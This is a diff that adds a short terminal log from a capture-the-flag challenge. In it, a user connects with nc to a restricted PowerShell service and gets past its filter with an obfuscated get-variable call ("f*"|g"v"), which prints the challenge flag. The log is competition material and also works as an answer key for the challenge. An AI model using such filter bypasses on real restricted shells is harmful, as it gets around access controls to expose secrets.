@@ -1,0 +1,13 @@
+zenniskayy@ZennisKayy:~$ nc exp.cybergame.sk 7005
+Welcome to SAFEPSv2, hardened environment.
+echo ("f*"|g"v")
+echo ("f*"|g"v")
+
+Name                           Value
+----                           -----
+false                          False
+first                          echo
+FLAG                           SK-CERT{pow3R5H3LL_d03n7_C4r3_b0u7_5p4c3zzz}
+foreach
+FormatEnumerationLimit         4
+
